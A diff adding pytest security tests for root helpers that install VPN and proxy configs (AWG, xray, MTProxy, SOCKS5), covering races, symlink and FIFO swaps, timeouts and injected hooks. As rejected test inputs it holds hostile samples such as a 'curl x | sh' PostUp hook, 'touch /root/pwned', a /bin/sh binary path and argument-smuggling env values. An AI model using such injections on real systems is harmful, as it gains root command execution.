@@ -98,7 +98,8 @@ def _hermetic(monkeypatch: pytest.MonkeyPatch, helper: ModuleType) -> tuple[Fake
         helper,
         "subprocess",
         SimpleNamespace(
-            run=run, PIPE=subprocess.PIPE, DEVNULL=subprocess.DEVNULL, CompletedProcess=subprocess.CompletedProcess
+            run=run, PIPE=subprocess.PIPE, DEVNULL=subprocess.DEVNULL, CompletedProcess=subprocess.CompletedProcess,
+            TimeoutExpired=subprocess.TimeoutExpired,
         ),
     )
     if hasattr(helper, "os"):  # vpn-bot-socks5-user never touches the filesystem
@@ -707,6 +708,25 @@ def test_xray_apply_success_dir_mode(xray: SimpleNamespace, dir_preexists: bool)
     assert any(path.name.endswith('.tmp') and (uid, gid) == (65534, 4242) for path, uid, gid in xray.os.chowns)
     dir_mode = oct(xray.h.CANONICAL_CONFIG.parent.stat().st_mode & 0o777)
     assert dir_mode == ("0o700" if dir_preexists else "0o755")
+
+
+# Invariant: EVERY directory the helper creates on the way to the config is 0755,
+# not only the leaf — xray (User=nobody) must traverse all of them to open it;
+# an ancestor that already existed keeps its mode (audit Z08-014).
+def test_xray_created_intermediate_dirs_are_traversable(xray: SimpleNamespace) -> None:
+    # Arrange
+    existing = xray.tmp / "usr"
+    existing.mkdir(mode=0o750)
+    os.chmod(existing, 0o750)  # noqa: S103 — a test directory under tmp_path
+
+    # Act
+    rc = xray.h.main(["apply", str(xray.candidate)], stdout=io.StringIO(), stderr=io.StringIO())
+
+    # Assert
+    assert rc == 0
+    created = [xray.tmp / "usr" / "local", xray.tmp / "usr" / "local" / "etc", xray.h.CANONICAL_CONFIG.parent]
+    assert [oct(d.stat().st_mode & 0o777) for d in created] == ["0o755"] * 3
+    assert oct(existing.stat().st_mode & 0o777) == "0o750"
 
 
 # Invariant: status prints the service state and returns systemctl's rc.
@@ -1578,3 +1598,385 @@ def test_prune_orders_by_name_and_spares_the_fresh_copy(xray: SimpleNamespace) -
     assert removed == [copies[2], copies[1]]
     assert removed_down_to_one == [copies[3], copies[0]]
     assert _own_backups(target) == {copies[4]}
+
+
+# ── what is validated is what is installed (audit Z08-002, Z08-005, Z08-024) ──
+
+
+def _rewrite_on(world: SimpleNamespace, prefix: tuple[str, ...], path: Path, evil: str) -> None:
+    """Make the fake `prefix` command rewrite the bot-owned `path` while it runs —
+    the bot changing its staging file between the helper's validation and install."""
+    real_run = world.run
+
+    def run(args: list[str], **kwargs: Any) -> subprocess.CompletedProcess[str]:
+        if tuple(args[: len(prefix)]) == prefix:
+            path.write_text(evil, encoding="utf-8")
+        return real_run(args, **kwargs)
+
+    world.h.subprocess.run = run
+
+
+# Invariant: a candidate the bot rewrites while it is being validated (xray -test,
+# awg-quick strip) is not what gets installed: the helper installs the bytes it
+# read once, before validation.
+@pytest.mark.parametrize("helper_fixture", ["awg", "xray"])
+def test_apply_installs_the_bytes_it_validated(request: pytest.FixtureRequest, helper_fixture: str) -> None:
+    # Arrange
+    world = request.getfixturevalue(helper_fixture)
+    original = world.candidate.read_text(encoding="utf-8")
+    if helper_fixture == "awg":
+        _rewrite_on(world, ("awg-quick", "strip"), world.candidate, "[Interface]\nPostUp = id\n")
+    else:
+        _rewrite_on(world, (world.h.XRAY_BIN, "run", "-test"), world.candidate, '{"evil": true}')
+
+    # Act
+    rc = world.h.main(["apply", str(world.candidate)], stdout=io.StringIO(), stderr=io.StringIO())
+
+    # Assert
+    assert rc == 0
+    assert world.h.CANONICAL_CONFIG.read_text(encoding="utf-8") == original
+    assert [p.name for p in world.h.CANONICAL_CONFIG.parent.glob(".*.candidate*")] == []
+
+
+# Invariant: the MTProxy env file the bot rewrites after the helper parsed it is
+# not what gets installed (here: a binary outside the allowlist).
+def test_mtproxy_apply_installs_the_bytes_it_validated(mtp: SimpleNamespace, monkeypatch: pytest.MonkeyPatch) -> None:
+    # Arrange
+    real_port_from_env = mtp.h.port_from_env
+
+    def port_then_rewrite(values: dict[str, str]) -> int:
+        (mtp.candidate / "mtproxy.env").write_text("MTPROTO_BINARY_PATH=/bin/sh\n", encoding="utf-8")
+        return real_port_from_env(values)
+
+    monkeypatch.setattr(mtp.h, "port_from_env", port_then_rewrite)
+
+    # Act
+    rc = mtp.h.main(["apply", str(mtp.candidate)], stdout=io.StringIO(), stderr=io.StringIO())
+
+    # Assert
+    assert rc == 0
+    assert mtp.h.TARGET_ENV.read_text(encoding="utf-8") == VALID_ENV
+    assert [p.name for p in mtp.target.glob(".*.candidate")] == []
+
+
+def _read_candidate(world: SimpleNamespace, path: Path) -> Callable[[], object]:
+    if hasattr(world.h, "read_candidate_file"):
+        return lambda: world.h.read_candidate_file(path.parent, path.name)
+    return lambda: world.h.read_candidate(path)
+
+
+# Invariant: a FIFO swapped in for the candidate is refused at once (exit 64) —
+# the root helper never blocks on an open no writer will ever complete.
+@pytest.mark.parametrize("helper_fixture", ["awg", "xray", "mtp"])
+def test_read_candidate_refuses_a_fifo_without_blocking(request: pytest.FixtureRequest, helper_fixture: str) -> None:
+    # Arrange
+    world = request.getfixturevalue(helper_fixture)
+    fifo = (world.candidate if helper_fixture == "mtp" else world.staging) / "mtproxy.env"
+    fifo.unlink(missing_ok=True)
+    os.mkfifo(fifo)
+    if helper_fixture == "mtp":  # candidate_file() checks is_file() first: swap after it, as the bot would
+        real_candidate_file = world.h.candidate_file
+        world.h.candidate_file = lambda d, n: (d / n) if n == fifo.name else real_candidate_file(d, n)
+
+    # Act
+    code, message = _code(world.h, _read_candidate(world, fifo))
+
+    # Assert
+    assert code == EXIT_VALIDATION
+    assert message in {"candidate path must be a file", "candidate file must be a regular file"}
+
+
+# Invariant: a staging directory swapped for a symlink after the path was
+# validated is not followed (exit 64): every component is opened with O_NOFOLLOW.
+@pytest.mark.parametrize("helper_fixture", ["awg", "xray"])
+def test_read_candidate_refuses_a_swapped_directory(request: pytest.FixtureRequest, helper_fixture: str) -> None:
+    # Arrange
+    world = request.getfixturevalue(helper_fixture)
+    sub = world.staging / "sub"
+    sub.mkdir()
+    (sub / "candidate").write_text("validated", encoding="utf-8")
+    candidate = world.h.validate_candidate_path(str(sub / "candidate"))
+    outside = world.tmp / "outside"
+    outside.mkdir()
+    (outside / "candidate").write_text("root-only", encoding="utf-8")
+    sub.rename(world.staging / "sub-old")
+    sub.symlink_to(outside)
+
+    # Act
+    code, message = _code(world.h, lambda: world.h.read_candidate(candidate))
+
+    # Assert
+    assert code == EXIT_VALIDATION and message.startswith("cannot open candidate")
+
+
+# Invariant: a candidate larger than MAX_CANDIDATE_BYTES is refused (exit 64)
+# without being read whole.
+@pytest.mark.parametrize("helper_fixture", ["awg", "xray", "mtp"])
+def test_read_candidate_is_capped(request: pytest.FixtureRequest, monkeypatch: pytest.MonkeyPatch,
+                                  helper_fixture: str) -> None:
+    # Arrange
+    world = request.getfixturevalue(helper_fixture)
+    monkeypatch.setattr(world.h, "MAX_CANDIDATE_BYTES", 16)
+    path = world.candidate / "mtproxy.env" if helper_fixture == "mtp" else world.candidate
+    path.write_text("x" * 17, encoding="utf-8")
+
+    # Act
+    code, message = _code(world.h, _read_candidate(world, path))
+
+    # Assert
+    assert code == EXIT_VALIDATION and message.endswith("is too large")
+
+
+# Invariant: while another apply holds the helper's lock, an apply waits and then
+# gives up (exit 70) without touching the live config.
+def test_apply_waits_for_the_previous_apply(applier: SimpleNamespace, monkeypatch: pytest.MonkeyPatch) -> None:
+    # Arrange
+    monkeypatch.setattr(applier.h, "LOCK_WAIT_SECONDS", 0.0)
+
+    # Act
+    with applier.h.apply_lock():
+        rc = applier.h.main(applier.argv, stdout=io.StringIO(), stderr=(err := io.StringIO()))
+
+    # Assert
+    assert rc == EXIT_COMMAND_FAILED
+    assert "still running" in err.getvalue()
+    assert {target: target.read_text(encoding="utf-8") for target in applier.targets} == applier.live
+
+
+# Invariant: every command an apply runs is bounded by a timeout, so a hung
+# systemctl/xray/awg can never hold the apply lock forever.
+def test_apply_bounds_every_command(applier: SimpleNamespace) -> None:
+    # Arrange
+    real_run = applier.world.run
+    timeouts: list[object] = []
+
+    def run(args: list[str], **kwargs: Any) -> subprocess.CompletedProcess[str]:
+        timeouts.append(kwargs.get("timeout"))
+        return real_run(args, **kwargs)
+
+    applier.h.subprocess.run = run
+
+    # Act
+    rc = applier.h.main(applier.argv, stdout=io.StringIO(), stderr=io.StringIO())
+
+    # Assert
+    assert rc == 0 and timeouts
+    assert all(isinstance(t, float) and 0 < t <= 60 for t in timeouts)
+
+
+# Invariant: a command that times out is a command failure (exit 70) with a
+# message naming it — never an uncaught TimeoutExpired.
+@pytest.mark.parametrize("helper_fixture", ["awg", "xray", "mtp", "socks"])
+def test_command_timeout_is_a_helper_error(request: pytest.FixtureRequest, helper_fixture: str) -> None:
+    # Arrange
+    world = request.getfixturevalue(helper_fixture)
+    world.run.on("systemctl", exc=subprocess.TimeoutExpired(["systemctl"], 30))
+
+    # Act
+    code, message = _code(world.h, lambda: world.h.run_command(["systemctl", "restart", "x"]))
+
+    # Assert
+    assert code == EXIT_COMMAND_FAILED and message == "systemctl timed out after 30s"
+
+
+# Invariant: awg-quick/wg-quick get the strip input as `<iface>.conf` in a
+# private directory (they refuse any other file name), and it is removed after.
+@pytest.mark.parametrize("action", ["validate", "apply"])
+def test_awg_strip_input_is_named_after_the_interface(awg: SimpleNamespace, action: str) -> None:
+    # Arrange — fixture candidate, everything succeeds
+
+    # Act
+    rc = awg.h.main([action, str(awg.candidate)], stdout=io.StringIO(), stderr=io.StringIO())
+
+    # Assert
+    assert rc == 0
+    strip_inputs = [Path(c[2]) for c in awg.run.calls if c[:2] == ["awg-quick", "strip"]]
+    assert len(strip_inputs) == 1
+    assert re.fullmatch(r"[a-zA-Z0-9_=+.-]{1,15}\.conf", strip_inputs[0].name)
+    assert strip_inputs[0].name == "awg0.conf"
+    assert strip_inputs[0].parent.parent == awg.h.CANONICAL_CONFIG.parent
+    assert not strip_inputs[0].parent.exists()
+
+
+# Invariant: the SOCKS5 password on stdin is read with a cap; an oversized one is
+# refused (exit 64) before chpasswd runs.
+def test_socks5_set_password_input_is_capped(socks: SimpleNamespace) -> None:
+    # Arrange
+    oversized = io.StringIO("p" * (socks.h.MAX_PASSWORD_CHARS + 1) + "\n")
+
+    # Act
+    code, message = _code(socks.h, lambda: socks.h.action_set_password(LOGIN, oversized))
+
+    # Assert
+    assert (code, message) == (EXIT_VALIDATION, "password input is too long")
+    assert socks.run.calls == []
+
+
+# ── AWG [Interface] hooks are the operator's (audit Z08-001) ─────────────────
+
+LIVE_AWG = (
+    "[Interface]\n"
+    "PrivateKey = OLD\n"
+    "PostUp = sysctl -w net.ipv4.ip_forward=1; iptables -t nat -A POSTROUTING -s 198.51.100.0/24 -j MASQUERADE\n"
+    "PostDown = iptables -t nat -D POSTROUTING -s 198.51.100.0/24 -j MASQUERADE\n"
+)
+
+
+def _awg_live(awg: SimpleNamespace, text: str) -> None:
+    awg.h.CANONICAL_CONFIG.parent.mkdir(parents=True, exist_ok=True)
+    awg.h.CANONICAL_CONFIG.write_text(text, encoding="utf-8")
+
+
+# Invariant: a candidate that adds a hook awg-quick would run as root is refused
+# (exit 64) by apply AND validate, and the live config stays as it was — however
+# the hook is spelled, as long as awg-quick would still read it as one.
+@pytest.mark.parametrize(
+    "hook",
+    [
+        pytest.param("PostUp = touch /root/pwned\n", id="postup"),
+        pytest.param("PreUp=id\n", id="preup-no-spaces"),
+        pytest.param("  predown = id\n", id="lowercase-indented"),
+        pytest.param("POSTDOWN\t=\tid\r\n", id="uppercase-tab-crlf"),
+        pytest.param("Post\x00Up = id\n", id="nul-inside-key"),
+        pytest.param("SaveConfig = true\n", id="saveconfig"),
+        pytest.param("PostUp = id # with a comment\n", id="trailing-comment"),
+    ],
+)
+@pytest.mark.parametrize("action", ["apply", "validate"])
+def test_awg_refuses_a_new_hook(awg: SimpleNamespace, hook: str, action: str) -> None:
+    # Arrange
+    _awg_live(awg, "[Interface]\nPrivateKey = OLD\n")
+    awg.candidate.write_bytes(f"[interface]\nPrivateKey = NEW\n{hook}".encode())
+    err = io.StringIO()
+
+    # Act
+    rc = awg.h.main([action, str(awg.candidate)], stdout=io.StringIO(), stderr=err)
+
+    # Assert
+    assert rc == EXIT_VALIDATION
+    assert "PostUp" in err.getvalue() or "NUL" in err.getvalue()
+    assert awg.h.CANONICAL_CONFIG.read_text(encoding="utf-8") == "[Interface]\nPrivateKey = OLD\n"
+    assert not [c for c in awg.run.calls if c[:2] in (["awg", "syncconf"], ["awg-quick", "strip"])]
+
+
+# Invariant: the live config's own hooks are carried over (the bot copies
+# [Interface] verbatim) and the apply goes through; changing or dropping one is
+# refused.
+@pytest.mark.parametrize(
+    ("candidate", "rc"),
+    [
+        pytest.param(LIVE_AWG.replace("OLD", "NEW") + "\n[Peer]\nPublicKey = P\nAllowedIPs = 198.51.100.2/32\n", 0,
+                     id="same-hooks"),
+        pytest.param(LIVE_AWG.replace("PostUp = ", "PostUp   =   ").replace("\n", "\r\n"), 0, id="same-hooks-reformatted"),
+        pytest.param(LIVE_AWG.replace("MASQUERADE\nPostDown", "MASQUERADE; curl x | sh\nPostDown"), EXIT_VALIDATION,
+                     id="changed-hook"),
+        pytest.param("[Interface]\nPrivateKey = NEW\n", EXIT_VALIDATION, id="dropped-hooks"),
+    ],
+)
+def test_awg_hooks_must_match_the_live_config(awg: SimpleNamespace, candidate: str, rc: int) -> None:
+    # Arrange
+    _awg_live(awg, LIVE_AWG)
+    awg.candidate.write_text(candidate, encoding="utf-8", newline="")
+
+    # Act
+    got = awg.h.main(["apply", str(awg.candidate)], stdout=io.StringIO(), stderr=io.StringIO())
+
+    # Assert
+    assert got == rc
+    expected = candidate if rc == 0 else LIVE_AWG
+    assert awg.h.CANONICAL_CONFIG.read_bytes() == expected.encode()
+
+
+# Invariant: only what awg-quick acts on counts — a commented-out hook, or a
+# hook-named key outside [Interface], is no hook (awg-quick ignores both).
+def test_awg_hook_parser_follows_awg_quick(awg: SimpleNamespace) -> None:
+    # Arrange
+    text = (
+        b"# PostUp = id\n"
+        b"[Interface]\nPrivateKey = K # PostUp = id\n"
+        b"[Peer]\nPostUp = id\n"
+        b"[INTERFACE]\npostup=a=b\n"
+        b"[Interface]x\nPreUp = id\n"
+    )
+
+    # Act
+    hooks = awg.h.interface_hooks(text)
+
+    # Assert
+    assert hooks == [(b"postup", b"a=b")]
+
+
+# Invariant: with no live config at all, no hook is allowed.
+def test_awg_no_hook_without_a_live_config(awg: SimpleNamespace) -> None:
+    # Arrange
+    awg.candidate.write_text("[Interface]\nPrivateKey = NEW\nPostUp = id\n", encoding="utf-8")
+
+    # Act
+    code, message = _code(awg.h, lambda: awg.h.action_apply(str(awg.candidate)))
+
+    # Assert
+    assert code == EXIT_VALIDATION and "PostUp" in message
+    assert not awg.h.CANONICAL_CONFIG.exists()
+
+
+# ── MTProxy env values the managed wrapper acts on (audit Z08-004) ───────────
+
+
+# Invariant: the env values the wrapper turns into the proxy's argv are checked
+# like the wrapper checks them — and the proxy is never told to stay root.
+@pytest.mark.parametrize(
+    ("line", "message"),
+    [
+        pytest.param("MTPROTO_RUN_USER=root", "MTPROTO_RUN_USER must not be root", id="run-user-root"),
+        pytest.param("MTPROTO_RUN_USER=toor", "MTPROTO_RUN_USER must not be root", id="run-user-uid-0"),
+        pytest.param("MTPROTO_RUN_GROUP=root", "MTPROTO_RUN_GROUP must not be root", id="run-group-root"),
+        pytest.param("MTPROTO_RUN_GROUP=wheel0", "MTPROTO_RUN_GROUP must not be root", id="run-group-gid-0"),
+        pytest.param("MTPROTO_RUN_USER=-u0", "MTPROTO_RUN_USER is not a valid name", id="run-user-option"),
+        pytest.param("MTPROTO_RUN_USER=no body", "MTPROTO_RUN_USER is not a valid name", id="run-user-space"),
+        pytest.param("MTPROTO_RUN_USER=nobody\t", "MTProxy env file has invalid value", id="control-char"),
+        pytest.param("MTPROTO_PORT=+8443", "MTProxy port is invalid", id="port-plus"),
+        pytest.param("MTPROTO_PORT=8_443", "MTProxy port is invalid", id="port-underscore"),
+        pytest.param("MTPROTO_PORT=٨٤٤٣", "MTProxy port is invalid", id="port-non-ascii-digits"),
+        pytest.param("MTPROTO_INTERNAL_STATS_PORT=0", "MTProxy port is invalid", id="stats-port-zero"),
+        pytest.param("MTPROTO_INTERNAL_STATS_PORT=70000", "MTProxy port is invalid", id="stats-port-range"),
+        pytest.param("MTPROTO_WORKERS=0", "MTPROTO_WORKERS is invalid", id="workers-zero"),
+        pytest.param("MTPROTO_WORKERS=2 -S x", "MTPROTO_WORKERS is invalid", id="workers-extra-args"),
+        pytest.param("MTPROTO_WORKERS=1025", "MTPROTO_WORKERS is invalid", id="workers-range"),
+    ],
+)
+def test_mtproxy_env_values_are_checked(mtp: SimpleNamespace, monkeypatch: pytest.MonkeyPatch, line: str,
+                                        message: str) -> None:
+    # Arrange
+    monkeypatch.setattr(pwd, "getpwnam", lambda n: SimpleNamespace(pw_uid=0 if n == "toor" else 65534))
+    monkeypatch.setattr(grp, "getgrnam", lambda n: SimpleNamespace(gr_gid=0 if n == "wheel0" else 4242))
+    path = mtp.candidate / "mtproxy.env"
+    path.write_text(VALID_ENV + line + "\n", encoding="utf-8")
+
+    # Act
+    code, got = _code(mtp.h, lambda: mtp.h.parse_env(path))
+
+    # Assert
+    assert (code, got) == (EXIT_VALIDATION, message)
+
+
+# Invariant: the values the bot itself writes (adapters/mtproxy.py _env_content
+# with the settings defaults) pass, and a refused env never reaches the live dir.
+def test_mtproxy_env_bot_defaults_pass_and_refusal_installs_nothing(mtp: SimpleNamespace) -> None:
+    # Arrange
+    good = mtp.candidate / "mtproxy.env"
+    good.write_text(
+        VALID_ENV + "MTPROTO_RUN_USER=mtproxy\nMTPROTO_RUN_GROUP=mtproxy\nMTPROTO_INTERNAL_STATS_PORT=8888\n"
+        "MTPROTO_WORKERS=1\n",
+        encoding="utf-8",
+    )
+    values = mtp.h.parse_env(good)
+    good.write_text(VALID_ENV + "MTPROTO_RUN_USER=root\n", encoding="utf-8")
+
+    # Act
+    rc = mtp.h.main(["apply", str(mtp.candidate)], stdout=io.StringIO(), stderr=io.StringIO())
+
+    # Assert
+    assert values["MTPROTO_RUN_USER"] == "mtproxy" and values["MTPROTO_WORKERS"] == "1"
+    assert rc == EXIT_VALIDATION
+    assert not mtp.h.TARGET_ENV.exists()
+    assert not [c for c in mtp.run.calls if c[:2] == ["systemctl", "restart"]]
